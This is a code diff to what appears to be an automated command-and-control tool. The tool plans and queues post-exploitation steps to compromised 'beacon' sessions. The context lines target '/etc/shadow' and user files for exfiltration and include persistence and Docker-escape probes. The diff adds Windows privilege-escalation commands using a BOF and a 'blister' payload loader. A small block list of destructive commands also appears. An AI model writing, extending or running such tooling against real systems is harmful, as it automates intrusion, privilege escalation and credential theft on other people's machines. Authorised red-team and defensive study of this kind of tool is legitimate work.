@@ -67,6 +67,7 @@ EXFIL_TARGETS_LINUX = ("/etc/passwd", "/etc/shadow")
 EXFIL_TARGETS_WINDOWS = ("%USERPROFILE%\\Desktop",)
 
 PRIVESC_COMMAND = "escalatelin:"
+WINDOWS_PRIVESC_COMMANDS = ("bof:probofs_sudo", "blister:load")
 PERSIST_COMMAND = "persist:"
 
 DOCKER_ESCAPE_GOAL_WORDS = ("docker", "escape", "container", "host")
@@ -129,6 +130,7 @@ CAPABILITY_PREFIXES = (
     "isvm:",
     "sandbox:",
     "bof:",
+    "blister:",
 )
 
 FORBIDDEN_COMMANDS = ("terminate", "rm -rf", "shutdown", "reboot", "mkfs", "dd if=")
@@ -533,7 +535,7 @@ def playbook_ladder(goal: str, platform: str) -> list[tuple[str, list[str]]]:
     ladder: list[tuple[str, list[str]]] = [
         ("awareness", list(probes)),
         ("discovery", list(discovery)),
-        ("privesc", [PRIVESC_COMMAND]),
+        ("privesc", list(WINDOWS_PRIVESC_COMMANDS) if windows else [PRIVESC_COMMAND]),
     ]
     if wants_docker_escape:
         ladder.append(("docker_escape", [DOCKER_SOCK_PROBE, DOCKER_CAPS_PROBE]))
@@ -941,10 +943,20 @@ def heuristic_plan(
     if platform not in ("linux", "windows") and sessions_dir is not None:
         platform = _platform_from_os_json(sessions_dir) or platform
     seen_commands = {str(r.get("command", "")).strip() for r in records}
+    from modules.blister_support import logical_command_seen
+
     plan: list[str] = []
+    if platform == "windows":
+        for command in WINDOWS_PRIVESC_COMMANDS:
+            if command in seen_commands or logical_command_seen(command, records):
+                continue
+            validated_bof = _validate_candidate(command)
+            return [validated_bof] if validated_bof else []
     for _phase, commands in playbook_ladder(goal, platform):
         for command in commands:
             if command in seen_commands:
+                continue
+            if command.startswith(("bof:", "blister:")) and logical_command_seen(command, records):
                 continue
             plan.append(command)
             break
@@ -1342,7 +1354,27 @@ def run_beacon_loop(
                 sleep(config.round_interval_s)
             continue
         for command in plan:
-            ok = queue_beacon_command(safe_id, _wire_command(command, platform), sessions_dir=sessions_dir)
+            wire = _wire_command(command, platform)
+            if wire.startswith(("bof:", "blister:")):
+                try:
+                    from core.config import load_payload
+                    from modules.blister_support import materialize_command
+
+                    wire = materialize_command(
+                        wire,
+                        safe_id,
+                        payload=load_payload() or {},
+                        sessions_dir=sessions_dir,
+                        records=records,
+                    )
+                except Exception as exc:
+                    log(f"[beacon_loop] command materialization failed: {exc}")
+                    wire = ""
+            if not wire:
+                log(f"[beacon_loop] queue failed: {command}")
+                report.notes.append(f"queue failed: {command}")
+                continue
+            ok = queue_beacon_command(safe_id, wire, sessions_dir=sessions_dir)
             if ok:
                 queued_all.append(command)
                 log(f"[beacon_loop] queued: {command}")
